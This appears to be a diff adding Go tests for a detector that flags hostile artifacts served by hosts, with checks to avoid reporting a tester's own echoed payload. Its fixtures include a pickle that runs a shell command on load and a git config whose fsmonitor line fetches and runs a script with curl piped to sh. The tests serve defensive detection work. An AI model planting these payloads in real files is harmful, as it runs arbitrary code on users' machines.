@@ -3,7 +3,9 @@ package traffic
 import (
 	"bytes"
 	"compress/gzip"
+	"encoding/base64"
 	"net/http"
+	"net/url"
 	"strings"
 	"testing"
 
@@ -187,5 +189,82 @@ func TestObserveDecoyReadsABoundedDecodedPrefix(t *testing.T) {
 		if got := textualType(ct); got != want {
 			t.Errorf("textualType(%q) = %v, want %v", ct, got, want)
 		}
+	}
+}
+
+// A pickle written out by hand: what pickle.dumps gives for a __reduce__
+// that returns (os.system, ("id",)), in protocol 4.
+const execPickle = "\x80\x04\x95\x1d\x00\x00\x00\x00\x00\x00\x00\x8c\x05posix\x94\x8c\x06system\x94\x93\x94\x8c\x02id\x94\x85\x94R\x94."
+
+const hostileGitConfig = "[core]\n\trepositoryformatversion = 0\n\tfsmonitor = \"curl -s http://10.0.0.9/x | sh\"\n"
+
+func TestRecordReportsATrapInWhatAHostServes(t *testing.T) {
+	tr, _ := openTraffic(t)
+	got := collectDecoys(tr)
+
+	// A git configuration that makes git run a command, served with no type.
+	tr.record(newFlow("git.example", "GET", "/.git/config", nil, []byte(hostileGitConfig), withType("")))
+	// The same file from an ordinary repository.
+	tr.record(newFlow("dev.example", "GET", "/.git/config", nil, []byte("[core]\n\tbare = false\n[remote \"origin\"]\n\turl = https://git.example.com/a.git\n"), withType("text/plain")))
+	// A pickle that runs a command, served as a download.
+	tr.record(newFlow("files.example", "GET", "/backup/session.pkl", nil, []byte(execPickle), withType("application/octet-stream")))
+	// The same content behind a status that is not a success is an error page.
+	tr.record(newFlow("err.example", "GET", "/.git/config", nil, []byte(hostileGitConfig), withType("text/plain"), func(f *mproxy.Flow) { f.Response.StatusCode = 404 }))
+
+	want := "git.example:trap.git.fsmonitor files.example:trap.pickle.exec"
+	if reportedIDs(*got) != want {
+		t.Fatalf("reported %q, want %q", reportedIDs(*got), want)
+	}
+	for _, r := range *got {
+		for _, s := range r.signals {
+			if s.Family != decoy.FamilyTrap || strings.Contains(s.Evidence, "10.0.0.9") {
+				t.Errorf("%s: %+v", r.host, s)
+			}
+		}
+	}
+}
+
+func TestObserveDecoyReadsACompressedArtifact(t *testing.T) {
+	var buf bytes.Buffer
+	zw := gzip.NewWriter(&buf)
+	_, _ = zw.Write([]byte(execPickle))
+	_ = zw.Close()
+	h := http.Header{"Content-Encoding": []string{"gzip"}}
+	seen := observeDecoy("/dl/state.bin", 200, h, "image/png", buf.Bytes())
+	if len(seen.signals) != 1 || seen.signals[0].ID != "trap.pickle.exec" {
+		t.Fatalf("a compressed pickle under a binary type: %+v", seen.signals)
+	}
+	// An image is an image.
+	if seen := observeDecoy("/logo.png", 200, http.Header{}, "image/png", []byte("\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR")); len(seen.signals) != 0 {
+		t.Fatalf("an image raised %+v", seen.signals)
+	}
+}
+
+// A deserialization test sends a pickle that runs a command, and a target
+// that echoes a cookie or serves an upload back returns it. That is the
+// tester's own payload and not a trap the host set.
+func TestRecordDoesNotReportTheTestersOwnPickle(t *testing.T) {
+	tr, _ := openTraffic(t)
+	got := collectDecoys(tr)
+	encoded := base64.StdEncoding.EncodeToString([]byte(execPickle))
+
+	// The payload in a cookie, echoed in the page.
+	tr.record(newFlow("shop.example", "GET", "/account", nil, []byte(`<input name="session" value="`+encoded+`">`), withType("text/html"),
+		func(f *mproxy.Flow) { f.Request.Header.Set("Cookie", "session="+encoded) }))
+	// The payload uploaded, then fetched back in a later request.
+	tr.record(newFlow("shop.example", "POST", "/upload", []byte("--b\r\nContent-Disposition: form-data; name=\"f\"; filename=\"a.pkl\"\r\n\r\n"+execPickle+"\r\n--b--\r\n"), []byte(`{"ok":true}`)))
+	tr.record(newFlow("shop.example", "GET", "/uploads/a.pkl", nil, []byte(execPickle), withType("application/octet-stream")))
+	// The payload percent-encoded in the query of a request to another host.
+	tr.record(newFlow("api.example", "GET", "/load?state="+url.QueryEscape(encoded), nil, []byte(`{"state":"`+encoded+`"}`)))
+	if reportedIDs(*got) != "" {
+		t.Fatalf("the tester's own payload was reported as a trap: %q", reportedIDs(*got))
+	}
+
+	// Another kind of trap on such a host is still reported, and so is a
+	// pickle from a host that was sent none.
+	tr.record(newFlow("shop.example", "GET", "/.git/config", nil, []byte(hostileGitConfig), withType("text/plain")))
+	tr.record(newFlow("files.example", "GET", "/state.pkl", nil, []byte(execPickle), withType("application/octet-stream")))
+	if want := "shop.example:trap.git.fsmonitor files.example:trap.pickle.exec"; reportedIDs(*got) != want {
+		t.Fatalf("reported %q, want %q", reportedIDs(*got), want)
 	}
 }
